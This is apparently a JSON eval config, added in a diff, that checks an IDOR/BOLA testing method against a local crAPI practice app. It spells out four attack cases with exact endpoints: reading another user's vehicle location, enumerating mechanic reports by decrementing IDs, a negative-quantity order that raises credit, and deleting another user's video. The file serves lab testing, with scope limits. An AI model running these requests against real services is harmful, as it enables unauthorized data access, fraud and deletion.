@@ -1,0 +1,43 @@
+{
+  "_about": "Rot-detector + competency eval for api-idor-bola-method against local crAPI v1.1.5.",
+  "_run": "Bring crAPI up (practice/crAPI/deploy/docker: docker compose up -d; needs OrbStack engine). Register two accounts A,B via the UI/Mailhog, grab their JWTs, then run each case with rig/verify/prove-idor.py using the endpoints below. crAPI is localhost => scope-gate auto-green.",
+  "base": "http://localhost:8888",
+  "auth": "Authorization: Bearer <JWT>  (A=attacker, B=victim; register both, each adds a vehicle)",
+  "cases": [
+    {
+      "name": "ch1-vehicle-location-bola",
+      "class": "BOLA",
+      "id_format": "uuidv4-opaque-leaked",
+      "leak": { "method": "GET", "path": "/community/api/v2/community/posts/recent", "extract": "vehicleid (of other users)" },
+      "target": { "method": "GET", "path": "/identity/api/v2/vehicle/{B_vehicleid}/location", "as": "A" },
+      "expect": "CONFIRMED: A (200) returns B's coordinates; marker = B's vehicleid/plate present in A's body and absent from A's own vehicle response",
+      "false_positive": "A 200 that returns A's OWN vehicle location (server re-scoped) => body-diff catches it"
+    },
+    {
+      "name": "ch2-mechanic-report-bola-secondorder",
+      "class": "BOLA-second-order",
+      "id_format": "sequential-int",
+      "seed": { "method": "POST", "path": "/workshop/api/merchant/contact_mechanic", "as": "A", "extract": "report_link -> report_id=N" },
+      "target": { "method": "GET", "path": "{report_link}?report_id={N-1}", "as": "A" },
+      "expect": "CONFIRMED: decrementing report_id returns another user's mechanic report (different owner marker)",
+      "safety": "pull <=5 ids to prove the pattern, then stop"
+    },
+    {
+      "name": "ch8-order-mass-assignment-bopla",
+      "class": "BOPLA/mass-assignment",
+      "id_format": "n/a-property",
+      "target": { "method": "POST", "path": "/workshop/api/shop/orders", "as": "A", "body": { "product_id": "<seat>", "quantity": -1 } },
+      "expect": "CONFIRMED: negative quantity INCREASES available credit (refund without return); marker = credit delta > 0",
+      "safety": "your own account; -1 proves it, no need for -100"
+    },
+    {
+      "name": "ch7-delete-video-bfla",
+      "class": "BFLA",
+      "id_format": "sequential-int",
+      "target": { "method": "DELETE", "path": "/identity/api/v2/user/videos/{B_video_id}", "as": "A", "note": "predictable admin route; exact path may vary by crAPI build - confirm from the app's own delete request" },
+      "expect": "CONFIRMED: A deletes B's video via function-level authz gap (blind => re-read as B to confirm gone)",
+      "safety": "DESTRUCTIVE - eval runs against your OWN second account's object only; never a stranger's"
+    }
+  ],
+  "pass_criteria": "GREEN when ch1 + ch2 + ch8 reproduce CONFIRMED with correct body-diff verdicts (ch7 optional/destructive). A miss on an endpoint that used to work = rot (crAPI version drift) -> update paths."
+}
